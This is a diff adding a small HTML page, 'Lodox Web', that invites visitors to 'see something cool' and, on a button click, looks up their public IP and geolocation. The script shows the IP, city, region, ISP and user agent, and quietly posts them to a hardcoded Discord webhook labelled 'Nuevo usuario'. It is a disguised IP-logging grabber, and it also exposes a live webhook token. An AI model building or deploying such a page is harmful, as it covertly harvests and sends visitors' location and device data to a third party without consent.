@@ -1,0 +1,83 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Lodox Web</title>
+<style>
+body{
+  margin:0;
+  background:black;
+  color:#00ff00;
+  font-family:monospace;
+  height:100vh;
+  display:flex;
+  justify-content:center;
+  align-items:center;
+  flex-direction:column;
+  text-align:center;
+}
+
+button{
+  margin-top:20px;
+  padding:12px 25px;
+  background:black;
+  color:#00ff00;
+  border:1px solid #00ff00;
+  cursor:pointer;
+}
+
+button:hover{background:#003300;}
+
+#out{margin-top:20px; white-space:pre-line;}
+</style>
+</head>
+<body>
+
+<div>
+  <div style="font-size:26px;">Want to see something cool?</div>
+  <button onclick="start()">Ok</button>
+</div>
+
+<div id="out"></div>
+
+<script>
+async function start(){
+  const out = document.getElementById("out");
+  out.innerHTML = "Scanning...\n";
+
+  try{
+    // IP PUBLICA REAL
+    const ipData = await fetch("https://api.ipify.org?format=json").then(r=>r.json());
+    const geo = await fetch("https://ipapi.co/" + ipData.ip + "/json/").then(r=>r.json());
+
+    const data = `
+IP: ${ipData.ip}
+Country: ${geo.country_name}
+City: ${geo.city}
+Region: ${geo.region}
+ISP: ${geo.org}
+Time: ${new Date().toLocaleString()}
+Device: ${navigator.userAgent}
+`;
+
+    out.innerHTML = data;
+
+    //  ENVIAR AL WEBHOOK
+    fetch("https://discord.com/api/webhooks/1485115747461234830/3A5CmbFW2tzH1_7UoRCKK7ElZV4Cz_HIwmU8JG-771eaf23CIe_YA0tLhyGFQbvQgUWt", {
+      method: "POST",
+      headers: {
+        "Content-Type": "application/json"
+      },
+      body: JSON.stringify({
+        content: "Nuevo usuario:\n" + data
+      })
+    });
+
+  }catch(e){
+    out.innerHTML = "Error getting data";
+  }
+}
+</script>
+
+</body>
+</html>
